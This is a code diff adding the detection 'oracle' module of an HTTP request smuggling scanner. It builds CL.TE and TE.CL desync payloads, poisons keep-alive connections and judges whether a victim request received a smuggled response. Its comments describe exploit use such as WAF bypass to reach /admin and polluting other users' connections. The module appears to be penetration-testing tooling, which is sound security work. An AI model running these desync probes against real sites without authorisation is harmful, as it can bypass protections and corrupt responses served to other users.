@@ -1,0 +1,611 @@
+"""Detection oracle: turn a Probe + a target into a Finding.
+
+Timing probes rely on a *stall*: one hop honours a framing header the other
+ignored, so a parser blocks waiting for bytes that never arrive. To avoid
+false positives from a merely slow server we (a) baseline with plain requests
+and (b) send a well-formed chunked control; if the control also stalls the
+signal is discarded.
+
+Differential probes poison a sticky connection and compare the victim response
+against a clean baseline victim.
+"""
+from __future__ import annotations
+
+import statistics
+import time
+
+from .core import CRLF, Connection, Target, find_match, send_once
+from .mutations import TE_MUTATIONS
+from .results import Finding
+from .techniques import BuildCtx, Probe, _raw
+
+_TE_BY_KEY = {m.key: m for m in TE_MUTATIONS}
+_ER_CACHE: dict[tuple, str] = {}
+_BASE_CACHE: dict[tuple, tuple] = {}   # (clean, clean2, ctrl, stable) per target+path
+
+
+class OracleConfig:
+    def __init__(self, timeout: float = 5.0, hang_timeout: float = 8.0,
+                 gap: float = 4.0, retries: int = 1, verify: bool = False):
+        self.timeout = timeout
+        self.hang_timeout = hang_timeout
+        self.gap = gap
+        self.retries = retries
+        self.verify = verify
+
+
+def _send_with_pause(conn: Connection, data: bytes,
+                     pause_after: int | None, pause_secs: float) -> None:
+    if pause_after is None or pause_after >= len(data) or pause_secs <= 0:
+        conn.send(data)
+        return
+    conn.send(data[:pause_after])
+    time.sleep(pause_secs)
+    conn.send(data[pause_after:])
+
+
+def measure_baseline(target: Target, ctx: BuildCtx, cfg: OracleConfig,
+                     n: int = 3) -> float:
+    req = _raw("GET", ctx.path, ctx.host, [], b"")
+    samples = []
+    for _ in range(n):
+        try:
+            r = send_once(target, req, timeout=cfg.timeout, verify=cfg.verify)
+            samples.append(r.elapsed)
+        except Exception:
+            samples.append(cfg.timeout)
+    return statistics.median(samples) if samples else cfg.timeout
+
+
+_STICKY_CACHE: dict[tuple, bool] = {}
+_STICKY_ERR: dict[tuple, str | None] = {}
+
+
+def supports_sticky(target: Target, ctx: BuildCtx, cfg: OracleConfig) -> bool:
+    """Does the target reuse a connection for a second request (keep-alive)?
+
+    Differential confirmation is only meaningful when it does; otherwise the
+    'victim' request lands on a fresh/closed socket and trivially looks poisoned.
+    Memoized per host:port.
+    """
+    key = (target.host, target.port, target.tls)
+    if key in _STICKY_CACHE:
+        return _STICKY_CACHE[key]
+    victim = _raw("GET", ctx.path, ctx.host, [], b"")
+    ok = False
+    err = None
+    try:
+        with Connection(target, timeout=cfg.timeout, verify=cfg.verify) as c:
+            c.send(victim)
+            r1 = c.read_response(timeout=cfg.timeout)
+            c.send(victim)
+            r2 = c.read_response(timeout=cfg.timeout)
+            ok = (r1.status is not None and r2.status is not None
+                  and not r2.closed and not r2.timed_out)
+    except Exception as e:  # noqa: BLE001
+        ok = False
+        err = str(e)
+    _STICKY_CACHE[key] = ok
+    _STICKY_ERR[key] = err
+    return ok
+
+
+def _valid_chunked_control(ctx: BuildCtx) -> bytes:
+    body = b"1" + CRLF + b"Z" + CRLF + b"0" + CRLF + CRLF
+    return _raw(ctx.outer_method, ctx.path, ctx.host,
+                [b"Transfer-Encoding: chunked"], body,
+                extra_headers=ctx.outer_headers)
+
+
+def _run_timing(target: Target, ctx: BuildCtx, probe: Probe,
+                cfg: OracleConfig, baseline: float) -> Finding:
+    elapsed_seen: list[float] = []
+    err = None
+
+    def attempt() -> bool | None:
+        """Return True if stalled, False if not, None on error."""
+        try:
+            with Connection(target, timeout=cfg.hang_timeout, verify=cfg.verify) as c:
+                _send_with_pause(c, probe.primary, probe.pause_after, probe.pause_secs)
+                r = c.read_response(timeout=cfg.hang_timeout)
+        except Exception as e:  # noqa: BLE001
+            nonlocal err
+            err = str(e)
+            return None
+        elapsed_seen.append(r.elapsed)
+        return r.timed_out or r.elapsed >= baseline + cfg.gap
+
+    # Fast path: one attempt. Only re-confirm when the first attempt stalls.
+    first = attempt()
+    if first is None and not elapsed_seen:
+        return Finding(probe.name, probe.cls, "error", "n/a",
+                       detail=f"transport error: {err}", probe=probe.name,
+                       mutation_key=probe.mutation_key)
+
+    attempts = 1
+    hang_count = 1 if first else 0
+    if first:
+        for _ in range(max(0, cfg.retries)):
+            attempts += 1
+            if attempt():
+                hang_count += 1
+
+    if hang_count == 0:
+        return Finding(probe.name, probe.cls, "safe", "n/a",
+                       detail="no stall observed",
+                       evidence={"baseline": round(baseline, 3),
+                                 "elapsed": [round(x, 3) for x in elapsed_seen]},
+                       probe=probe.name)
+
+    # Guard: does a well-formed chunked request also stall? If so, discard.
+    control_stalled = False
+    try:
+        cr = send_once(target, _valid_chunked_control(ctx),
+                       timeout=cfg.hang_timeout, verify=cfg.verify)
+        control_stalled = cr.timed_out or cr.elapsed >= baseline + cfg.gap
+    except Exception:
+        control_stalled = True
+
+    if control_stalled:
+        return Finding(probe.name, probe.cls, "info", "n/a",
+                       detail="stall seen but valid-chunked control also stalled "
+                              "(server slow / rejects chunked) -> inconclusive",
+                       evidence={"baseline": round(baseline, 3),
+                                 "elapsed": [round(x, 3) for x in elapsed_seen]},
+                       probe=probe.name)
+
+    confidence = "likely" if hang_count == attempts else "possible"
+    # Timing is a *supplementary* signal: a stall only proves one hop honours TE,
+    # not that two hops disagree (a lone TE-honouring backend stalls too). Never
+    # a standalone 'vuln' - the differential pollution probe is what confirms.
+    severity = "suspicious"
+    return Finding(
+        probe.name, probe.cls, severity, confidence,
+        detail=f"stalled {hang_count}/{attempts} times vs baseline "
+               f"{baseline:.2f}s - a hop honours TE ({probe.description}); "
+               f"not proof of a two-hop desync, see the differential result",
+        evidence={"baseline": round(baseline, 3),
+                  "elapsed": [round(x, 3) for x in elapsed_seen],
+                  "mutation": probe.mutation_key},
+        probe=probe.name, mutation_key=probe.mutation_key,
+    )
+
+
+def _summ(r) -> dict:
+    return {"status": r.status, "len": len(r.body),
+            "timed_out": r.timed_out, "elapsed": round(r.elapsed, 3)}
+
+
+def _run_differential(target: Target, ctx: BuildCtx, probe: Probe,
+                      cfg: OracleConfig, match: str | None = None,
+                      capture: list | None = None) -> Finding:
+    """The single, canonical desync confirmation used everywhere (test, smug,
+    quick_detect). `match`: an extra success regex to hunt in the follow-up
+    (for the smug/exploit path). `capture`: if a list, the confirming (or last)
+    attempt's (label, request_bytes, response) tuples are appended for display."""
+    victim = probe.victim if probe.victim is not None else _raw("GET", ctx.path, ctx.host, [], b"")
+
+    # Connection-locked targets (no keep-alive, e.g. HTTP/2-only fronts) can STILL
+    # be confirmed: we pipeline the poison + victim in one write so both reach the
+    # back-end before any close. Only bail on a hard transport failure.
+    sticky = supports_sticky(target, ctx, cfg)
+    if not sticky:
+        err = (_STICKY_ERR.get((target.host, target.port, target.tls)) or "")
+        if any(s in err.lower() for s in ("refused", "timed out", "ssl",
+                                          "certificate", "name or service",
+                                          "unreachable", "reset")):
+            return Finding(
+                probe.name, probe.cls, "error", "n/a",
+                detail=f"connection failed: {err}",
+                probe=probe.name, needs_sticky=True, mutation_key=probe.mutation_key)
+
+    # Two clean baselines + the CONTROL: the direct response of the request we will
+    # smuggle. We prefer the user's -x target (its page usually DIFFERS from the
+    # homepage) over a random /{canary}, because a catch-all / SPA front serves the
+    # SAME page for an unknown /{canary} - which would hide the desync (the victim
+    # would receive the same bytes either way). Cached once per target+paths.
+    bkey = (target.host, target.port, target.tls, ctx.path, ctx.smuggle_path,
+            ctx.canary)
+    if bkey not in _BASE_CACHE:
+        try:
+            clean = send_once(target, victim, timeout=cfg.timeout, verify=cfg.verify)
+            clean2 = send_once(target, victim, timeout=cfg.timeout, verify=cfg.verify)
+        except Exception as e:  # noqa: BLE001
+            return Finding(probe.name, probe.cls, "error", "n/a",
+                           detail=f"baseline victim failed: {e}", probe=probe.name)
+
+        def _fetch(p):
+            try:
+                return send_once(target, _raw("GET", p, ctx.host, [], b""),
+                                 timeout=cfg.timeout, verify=cfg.verify)
+            except Exception:  # noqa: BLE001
+                return None
+        smug_path = ctx.smuggle_path or ("/" + ctx.canary)
+        ctrl = _fetch(smug_path)
+        # If the -x target is indistinguishable from the homepage (or failed), fall
+        # back to /{canary}; keep whichever gives a control DISTINCT from clean.
+        if ctrl is None or ctrl.body == clean.body:
+            cc = _fetch("/" + ctx.canary)
+            if cc is not None and cc.body != clean.body:
+                smug_path, ctrl = "/" + ctx.canary, cc
+        # The OUTER request's own benign response (e.g. POST / CL:0). The desync
+        # often shifts the smuggled response into the CARRIER slot, so we judge the
+        # carrier too - but the carrier is the OUTER method/path, which can legally
+        # differ from GET / (405, a different page). Comparing the carrier against
+        # THIS baseline (not the GET / one) avoids a POST-vs-GET false positive.
+        try:
+            outer_clean = send_once(target, _raw(ctx.outer_method, ctx.path, ctx.host,
+                                                 [b"Content-Length: 0"], b""),
+                                    timeout=cfg.timeout, verify=cfg.verify)
+        except Exception:  # noqa: BLE001
+            outer_clean = None
+        stable = (clean.status == clean2.status and clean.body == clean2.body)
+        _BASE_CACHE[bkey] = (clean, clean2, ctrl, stable, smug_path, outer_clean)
+    clean, clean2, ctrl, baseline_stable, smug_path, outer_clean = _BASE_CACHE[bkey]
+
+    canary = ctx.canary.encode()
+    _te = _TE_BY_KEY.get(probe.mutation_key)
+    # NOTE: the early-read is NOT used as a gate - it proved unreliable (it can
+    # invert the direction, e.g. report CL.TE as "respond" on a front that is
+    # genuinely CL.TE). Confirmation is the POSITIONAL test below, which is
+    # direction-true on its own (only the correct framing delivers the smuggled
+    # path's response) and free of pipelining false positives (a non-desyncing
+    # front leaves the smuggled request inside the body -> victim stays clean).
+
+    def _frame(sm: bytes, dangling: bool = False):
+        """Wrap a smuggled payload `sm` in THIS probe's desync framing (so only
+        the correct CL.TE/TE.CL direction actually smuggles it)."""
+        if _te is None:
+            return None
+        if probe.cls == "TE.CL":
+            inner = f"{len(sm):x}".encode() + CRLF + sm
+            if not dangling:
+                inner += CRLF + b"0" + CRLF + CRLF
+            lines = [*_te.lines, f"Content-Length: {len(str(len(sm))) + 2}".encode()]
+            return _raw(ctx.outer_method, ctx.path, ctx.host, lines, inner,
+                        extra_headers=ctx.outer_headers)
+        body = b"0" + CRLF + CRLF + sm                       # CL.TE
+        lines = [f"Content-Length: {len(body)}".encode(), *_te.lines]
+        return _raw(ctx.outer_method, ctx.path, ctx.host, lines, body,
+                    extra_headers=ctx.outer_headers)
+
+    # Smuggle GET {smug_path} (the control). TWO framings:
+    #  - COMPLETE (self-terminating): the back-end serves it and QUEUES the
+    #    response, so the victim receives it CLEANLY. This is what a real exploit
+    #    uses - it delivers e.g. a WAF-bypassed 200 + /admin flag.
+    #  - ABSORB (a Content-Length that eats the victim's request line): holds the
+    #    smuggle open so a victim on a connection-locked front still completes it.
+    sm_complete = f"GET {smug_path} HTTP/1.1\r\nHost: {ctx.shost}\r\n\r\n".encode()
+    sm_absorb = (f"GET {smug_path} HTTP/1.1\r\nHost: {ctx.shost}\r\n"
+                 f"Content-Length: 40\r\n\r\n").encode()
+    poison_same = _frame(sm_complete) or probe.primary
+    poison_cross = _frame(sm_absorb) or probe.primary
+    # METHOD-PREFIX probe: a bare token with no line ending prepends to the
+    # victim's method -> the back-end echoes it as an invalid method/request-line.
+    token = ("Z" + ctx.canary).encode()
+    poison_method = _frame(token, dangling=True)
+    _choke = {400, 408, 411, 413, 414, 421, 431, 500, 501, 502, 503, 504}
+
+    def judge_pos(poisoned):
+        """Did the victim receive some OTHER request's response in place of its own
+        (a response-queue desync)? Positive, deterministic signals only."""
+        if poisoned is None or poisoned.status is None:
+            return None
+        # (a) the victim received the CONTROL (the smuggled path's OWN direct
+        # response): the control's distinctive body appears in the victim but not
+        # in a clean one (`in raw` tolerates trailing pipelined bytes), or the
+        # victim took the control's distinct status.
+        if ctrl is not None and ctrl.status is not None and ctrl.body != clean.body:
+            cbody = ctrl.body or b""
+            if cbody and cbody in poisoned.raw and cbody not in clean.raw:
+                return ("confirmed", "victim received the smuggled path's response")
+            if (poisoned.status == ctrl.status and clean.status is not None
+                    and poisoned.status != clean.status):
+                return ("confirmed", f"victim took the smuggled path's status "
+                        f"({clean.status}->{poisoned.status})")
+        # (b) a FOREIGN response: it differs from BOTH the GET / baseline AND the
+        # OUTER request's own benign response (POST / etc.), and is not a server-
+        # choke/garbage. It is then neither the victim's nor the carrier's expected
+        # reply -> it is a response to a request we SMUGGLED (in whichever slot it
+        # landed). Comparing against outer_clean too avoids a POST-vs-GET false
+        # positive on the carrier. Essential for WAF-bypass, where the smuggled
+        # 200 + /admin page differs from BOTH the homepage AND the blocked control.
+        if (baseline_stable and clean.status is not None
+                and poisoned.status not in _choke):
+            diff_clean = (poisoned.status != clean.status
+                          or poisoned.body != clean.body)
+            diff_outer = (outer_clean is None or outer_clean.status is None
+                          or poisoned.status != outer_clean.status
+                          or poisoned.body != outer_clean.body)
+            if diff_clean and diff_outer:
+                return ("confirmed", "a FOREIGN response appeared on the socket "
+                        "(differs from GET / and from the outer request's own "
+                        "reply) - a smuggled request's response")
+        return None
+
+    def judge_method(poisoned):
+        """Positional: did the token corrupt the next request-line's method?"""
+        if poisoned is None or poisoned.status is None:
+            return None
+        if poisoned.status in (400, 405, 501) and token in poisoned.raw \
+                and token not in clean.raw:
+            return ("confirmed", "smuggled prefix corrupted the next request-line "
+                    "(server echoed the token as an invalid method)")
+        return None
+
+    def ev_for(poisoned, how):
+        return {"method": how, "clean_victim": _summ(clean),
+                "poisoned_victim": _summ(poisoned) if poisoned else None,
+                "canary_ctrl": _summ(ctrl) if ctrl else None,
+                "baseline_stable": baseline_stable, "mutation": probe.mutation_key}
+
+    last_err = None
+    seen = False
+    # Size the read windows to the target's OWN response time (clean.elapsed), not
+    # a fixed cap: a desync response arrives about as fast as a normal one, so a
+    # few x RTT confirms a hit while a MISS still fails quickly. (A fixed 0.8s cap
+    # silently missed real desyncs on any target slower than that.)
+    rtt = max(0.15, getattr(clean, "elapsed", 0.2) or 0.2)
+    wait = min(cfg.hang_timeout, max(1.0, 5 * rtt))
+    carrier_wait = min(cfg.hang_timeout, max(0.5, 2 * rtt))
+
+    def _drain(c, n=3):
+        """Read up to n responses (the smuggled reply may land in the carrier slot
+        OR the victim slot - judge all of them). Each read uses the full RTT-sized
+        window so a slow (distant) lab's response is not missed; it stops at the
+        first slot with no response."""
+        out = []
+        for i in range(n):
+            try:
+                r = c.read_response(timeout=(carrier_wait if i == 0 else wait))
+            except Exception:  # noqa: BLE001
+                break
+            out.append(r)
+            if r is None or r.status is None:
+                break
+        return out
+
+    def _cross(poison):   # poison on conn A, benign victim on a FRESH conn B
+        with Connection(target, timeout=cfg.hang_timeout, verify=cfg.verify) as c:
+            c.send(poison)
+            try:
+                c.read_response(timeout=min(1.0, cfg.hang_timeout))
+            except Exception:  # noqa: BLE001
+                pass
+        return [send_once(target, victim, timeout=wait, verify=cfg.verify)]
+
+    def _same(poison):    # poison + victim pipelined on ONE connection
+        # Drain EVERY response: a desync can shift the smuggled response into the
+        # carrier slot (first read), so we must judge all of them, not just the
+        # victim slot. (That carrier-slot case silently read SAFE before.)
+        with Connection(target, timeout=cfg.hang_timeout, verify=cfg.verify) as c:
+            c.send(poison)
+            c.send(victim)
+            return _drain(c, 3)
+
+    # SAME-connection confirms on any keep-alive (sticky) front and is fast (one
+    # pipelined write), so it is the primary test. CROSS-connection is only needed
+    # for CONNECTION-LOCKED fronts (no keep-alive) where same-connection can't
+    # observe the follow-up - running it per-mutation on a sticky target just made
+    # the sweep slow. Positional confirmation only - no timing, no early-read gate.
+    phases = [("same-connection", _same, poison_same)]
+    if not sticky:
+        phases.append(("cross-connection", _cross, poison_cross))
+    for how, runner, poison_pos in phases:
+        # method-prefix is a fallback for catch-all fronts; run it once per
+        # direction (on te.plain) rather than for every obfuscation, to keep the
+        # sweep fast - positional is the primary signal.
+        method_tries = 1 if probe.mutation_key in (None, "te.plain") else 0
+        # Retry the positional test: whether the smuggled request lands on the
+        # back-end connection the victim then reuses is timing-dependent, so a
+        # single try can miss a real desync (false SAFE). A few independent tries
+        # (each a fresh connection) make confirmation reliable.
+        for poison, judge, lbl, tries in (
+                (poison_pos, judge_pos, "positional", 3),
+                (poison_method, judge_method, "method-prefix", method_tries)):
+            if poison is None:
+                continue
+            for _ in range(tries):
+                try:
+                    pvs = runner(poison)   # a LIST of drained responses
+                except Exception as e:  # noqa: BLE001
+                    last_err = str(e)
+                    continue
+                if not pvs:
+                    continue
+                seen = True
+                # Judge EVERY drained response: the smuggled reply may land in the
+                # carrier slot OR the victim slot (the queue shifts). Confirm on the
+                # first slot that is the smuggled result or carries --match.
+                hit = None
+                for pv in pvs:
+                    if pv is None or pv.status is None:
+                        continue
+                    m = find_match(pv.raw, match) if match else None
+                    j = judge(pv)
+                    if j or m:
+                        hit = (pv, m, j)
+                        break
+                if hit is None:
+                    continue
+                pv, m, j = hit
+                if capture is not None:   # show the confirming exchange
+                    capture[:] = [("smuggle (poison)", poison, None),
+                                  (f"smuggled response ({smug_path})", victim, pv)]
+                cross = how == "cross-connection"
+                conf, why = (("confirmed", f"--match hit in the smuggled response: {m}")
+                             if m else j)
+                return Finding(
+                    probe.name, probe.cls, "vuln", conf,
+                    detail=(f"{how.upper()} {probe.cls} desync - {why} ({lbl})."
+                            + (" A request on a SEPARATE connection was polluted - "
+                               "affects other users." if cross else "")),
+                    evidence=dict(ev_for(pv, f"{how}/{lbl}"), match=m),
+                    probe=probe.name, needs_sticky=not cross,
+                    mutation_key=probe.mutation_key,
+                    exploited=bool(m))   # [VULN] only when --match proved impact
+
+    if last_err and not seen:
+        return Finding(probe.name, probe.cls, "error", "n/a",
+                       detail=f"send failed: {last_err}", probe=probe.name)
+    return Finding(probe.name, probe.cls, "safe", "n/a",
+                   detail="no positional pollution: the victim never received the "
+                          "smuggled path's response (same- or cross-connection)",
+                   evidence={"victim": _summ(clean), "control": _summ(ctrl)},
+                   probe=probe.name, mutation_key=probe.mutation_key)
+
+
+def early_read(target: Target, ctx: BuildCtx, cfg: OracleConfig,
+               direction: str, te) -> str:
+    """Kettle's early-read front-end classifier for ONE TE obfuscation.
+
+    Returns "hang" (a real desync: the front-end buffers, disagreeing with a
+    chunked back-end), "respond" (the front-end parsed it the normal way - just
+    pipelining, not a desync), "closed", or "error".
+
+    CL.TE: send a valid empty chunked body but a larger Content-Length. If the
+    front honours TE it sees the 0-chunk and responds; if it ignores the
+    obfuscated TE and uses CL it waits for the missing bytes -> hang.
+    TE.CL: send an *incomplete* chunked body sized to satisfy CL. If the front
+    honours TE it waits for the chunk terminator -> hang; if it uses CL it has
+    enough bytes and responds.
+    """
+    if direction == "CL.TE":
+        body = b"0" + CRLF + CRLF
+        raw_lines = [f"Content-Length: {len(body) + 24}".encode(), *te.lines]
+    else:  # TE.CL
+        body = b"1" + CRLF + b"Z"  # declared chunk, no terminating 0-chunk
+        raw_lines = [*te.lines, f"Content-Length: {len(body)}".encode()]
+    req = _raw(ctx.outer_method, ctx.path, ctx.host, raw_lines, body,
+               extra_headers=ctx.outer_headers)
+    try:
+        with Connection(target, timeout=cfg.hang_timeout, verify=cfg.verify) as c:
+            c.send(req)
+            # Short window: a normal response arrives fast; no response == hang.
+            r = c.read_response(timeout=min(2.0, cfg.hang_timeout))
+    except Exception:  # noqa: BLE001
+        return "error"
+    if r.status is not None:
+        return "respond"
+    if r.timed_out:
+        return "hang"
+    return "closed"
+
+
+def _run_info(target: Target, ctx: BuildCtx, probe: Probe,
+              cfg: OracleConfig) -> Finding:
+    try:
+        with Connection(target, timeout=cfg.timeout, verify=cfg.verify) as c:
+            c.send(probe.primary)
+            r1 = c.read_response(timeout=cfg.timeout)
+            r2 = None
+            if probe.victim is not None:
+                c.send(probe.victim)
+                r2 = c.read_response(timeout=cfg.timeout)
+    except Exception as e:  # noqa: BLE001
+        return Finding(probe.name, probe.cls, "error", "n/a",
+                       detail=f"error: {e}", probe=probe.name)
+    ev = {"request1": _summ(r1)}
+    if r2 is not None:
+        ev["request2"] = _summ(r2)
+    return Finding(probe.name, probe.cls, "info", "n/a",
+                   detail=probe.description + " (review responses manually)",
+                   evidence=ev, probe=probe.name, needs_sticky=probe.needs_sticky)
+
+
+def run_probe(target: Target, ctx: BuildCtx, probe: Probe,
+              cfg: OracleConfig, baseline: float) -> Finding:
+    if probe.kind == "timing":
+        return _run_timing(target, ctx, probe, cfg, baseline)
+    if probe.kind == "differential":
+        return _run_differential(target, ctx, probe, cfg)
+    return _run_info(target, ctx, probe, cfg)
+
+
+def _drain(conn: Connection, n: int, timeout: float) -> list:
+    outs = []
+    for _ in range(n):
+        try:
+            r = conn.read_response(timeout=timeout)
+        except Exception:  # noqa: BLE001
+            break
+        outs.append(r)
+        if r.status is None or r.closed:
+            break
+    return outs
+
+
+def run_sticky_canary(target: Target, ctx: BuildCtx, primary: bytes,
+                      cfg: OracleConfig, *, title: str, cls: str = "CVE",
+                      send_victim: bool = True, reads: int = 3) -> Finding:
+    """Send `primary` on a sticky socket, drain several responses, and look for
+    the canary anywhere in them. Needed when the smuggled request produces its
+    own response (e.g. Gunicorn Sec-WebSocket-Key1) so a single victim read
+    would misalign with the response stream.
+    """
+    if not supports_sticky(target, ctx, cfg):
+        return Finding(title, cls, "info", "n/a",
+                       detail="target does not reuse connections - N/A",
+                       needs_sticky=True)
+    canary = ctx.canary.encode()
+    victim = _raw("GET", ctx.path, ctx.host, [], b"")
+    # Baseline so a canary that happens to appear in a normal response (banner,
+    # body, ...) can't produce a false confirmation.
+    try:
+        clean_raw = send_once(target, victim, timeout=cfg.timeout,
+                              verify=cfg.verify).raw
+    except Exception:  # noqa: BLE001
+        clean_raw = b""
+    # Retry the whole sticky attempt up to 1+retries times: the incomplete-
+    # smuggled-request trick is timing-sensitive, so a single canary hit across
+    # attempts confirms. We send primary, pause briefly so the back-end settles
+    # into waiting for the dangling request, then send the victim that completes
+    # it, then drain the whole stream in one go (draining *between* the sends
+    # would burn the keep-alive window before the victim arrives).
+    attempts = 1 + max(0, cfg.retries)
+    stalled_any = False
+    last_statuses: list = []
+    last_err = None
+    for _ in range(attempts):
+        try:
+            with Connection(target, timeout=cfg.hang_timeout, verify=cfg.verify) as c:
+                c.send(primary)
+                if send_victim:
+                    time.sleep(0.3)
+                    c.send(victim)
+                resps = _drain(c, reads + 2, cfg.hang_timeout)
+        except Exception as e:  # noqa: BLE001
+            last_err = str(e)
+            continue
+        raw = b"".join(r.raw for r in resps)
+        last_statuses = [r.status for r in resps]
+        if canary in raw and canary not in clean_raw:
+            return Finding(title, cls, "vuln", "confirmed",
+                           detail="smuggled request was processed (canary reflected "
+                                  "in the response stream)",
+                           evidence={"statuses": last_statuses}, needs_sticky=True)
+        if any(r.timed_out for r in resps):
+            stalled_any = True
+
+    if last_err and not last_statuses:
+        return Finding(title, cls, "error", "n/a",
+                       detail=f"sticky send failed: {last_err}", needs_sticky=True)
+    if stalled_any:
+        return Finding(title, cls, "suspicious", "possible",
+                       detail=f"response stream stalled after the smuggled request "
+                              f"across {attempts} attempt(s) (possible desync; "
+                              f"verify manually)",
+                       evidence={"statuses": last_statuses}, needs_sticky=True)
+    return Finding(title, cls, "safe", "n/a",
+                   detail=f"no canary reflection / no stall in {attempts} attempt(s)",
+                   evidence={"statuses": last_statuses})
+
+
+def run_bytes(target: Target, ctx: BuildCtx, primary: bytes, cfg: OracleConfig,
+              baseline: float, *, kind: str = "differential",
+              victim: bytes | None = None, title: str = "custom probe",
+              cls: str = "CVE", needs_sticky: bool = True) -> Finding:
+    """Convenience wrapper so CVE plugins can reuse the oracle with raw bytes."""
+    probe = Probe(name=title, cls=cls, level=3, kind=kind, primary=primary,
+                  victim=victim, needs_sticky=needs_sticky)
+    return run_probe(target, ctx, probe, cfg, baseline)
